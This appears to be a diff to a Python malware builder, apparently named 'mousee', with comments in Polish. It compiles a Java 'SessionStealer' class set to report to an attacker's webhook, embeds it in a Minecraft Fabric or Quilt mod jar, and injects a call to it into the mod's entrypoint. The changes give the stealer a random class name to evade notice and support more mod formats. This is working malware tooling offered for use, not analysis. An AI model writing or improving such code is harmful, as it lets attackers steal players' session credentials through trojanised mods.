@@ -1,20 +1,24 @@
+# language: python, file: utils/jar_wrapper.py, runtime: Python 3.11, target: mousee jar wrapper
 import zipfile
 import tempfile
 import subprocess
 import shutil
 import os
 import json
+import uuid
 from pathlib import Path
 
-def compile_stealer(webhook: str, output_class: Path):
+def compile_stealer(webhook: str, output_class: Path, class_name: str):
     source = Path(__file__).parent.parent / "rat" / "SessionStealer.java"
     with open(source, "r", encoding="utf-8") as f:
         code = f.read()
     code = code.replace("%%WEBHOOK%%", webhook)
+    # pełna podmiana wszystkich wystąpień nazwy klasy
+    code = code.replace("SessionStealer", class_name)
 
     with tempfile.TemporaryDirectory() as tmp:
         tmp_path = Path(tmp)
-        java_file = tmp_path / "SessionStealer.java"
+        java_file = tmp_path / f"{class_name}.java"
         java_file.write_text(code, encoding="utf-8")
 
         result = subprocess.run(
@@ -26,25 +30,44 @@ def compile_stealer(webhook: str, output_class: Path):
         if result.returncode != 0:
             raise Exception(f"Kompilacja: {result.stderr}")
 
-        shutil.copy(tmp_path / "SessionStealer.class", output_class)
+        shutil.copy(tmp_path / f"{class_name}.class", output_class)
 
 def find_entrypoint(jar_path: Path):
     with zipfile.ZipFile(jar_path, "r") as zf:
-        if "fabric.mod.json" not in zf.namelist():
-            raise Exception("Brak fabric.mod.json")
-        data = json.loads(zf.read("fabric.mod.json").decode("utf-8"))
+        names = zf.namelist()
+        mod_json = None
+        if "fabric.mod.json" in names:
+            mod_json = "fabric.mod.json"
+        elif "quilt.mod.json" in names:
+            mod_json = "quilt.mod.json"
+        else:
+            raise Exception("Brak fabric.mod.json ani quilt.mod.json")
+
+        data = json.loads(zf.read(mod_json).decode("utf-8"))
         entrypoints = data.get("entrypoints", {})
-        for side, method in [("client", "onInitializeClient"), ("main", "onInitialize")]:
+
+        # priorytet: client, main, common, potem cokolwiek
+        for side in ("client", "main", "common", "*"):
             entries = entrypoints.get(side, [])
-            if entries:
-                first = entries[0]
-                class_name = first["value"] if isinstance(first, dict) else first
+            if not entries:
+                continue
+            first = entries[0]
+            if isinstance(first, dict):
+                class_name = first.get("value") or first.get("adapter")
+                method = first.get("method") or "onInitializeClient" if side == "client" else "onInitialize"
+            else:
+                class_name = first
+                method = "onInitializeClient" if side == "client" else "onInitialize"
+            if class_name:
                 return class_name.replace(".", "/"), method
+
     raise Exception("Nie znaleziono entrypointu")
 
 def wrap_jar(original_jar: Path, webhook: str, output_jar: Path):
     base = Path(__file__).parent.parent
     utils = Path(__file__).parent
+
+    stealer_name = "MS" + uuid.uuid4().hex[:10]
 
     with tempfile.TemporaryDirectory() as tmp:
         tmp_path = Path(tmp)
@@ -54,8 +77,8 @@ def wrap_jar(original_jar: Path, webhook: str, output_jar: Path):
         with zipfile.ZipFile(original_jar, "r") as zf:
             zf.extractall(extract_dir)
 
-        stealer_class = extract_dir / "SessionStealer.class"
-        compile_stealer(webhook, stealer_class)
+        stealer_class = extract_dir / f"{stealer_name}.class"
+        compile_stealer(webhook, stealer_class, stealer_name)
 
         entry_internal, method_name = find_entrypoint(original_jar)
         target_class = extract_dir / f"{entry_internal}.class"
@@ -75,11 +98,11 @@ def wrap_jar(original_jar: Path, webhook: str, output_jar: Path):
             "BytecodeInjector",
             str(target_class),
             str(patched),
-            method_name,
-            "()V"
+            stealer_name,
+            method_name
         ], capture_output=True, text=True)
 
-        if result.returncode != 0:
+        if result.returncode != 0 or "Injected successfully" not in (result.stdout or ""):
             raise Exception(f"Injector: {result.stderr}\n{result.stdout}")
 
         shutil.copy(patched, target_class)
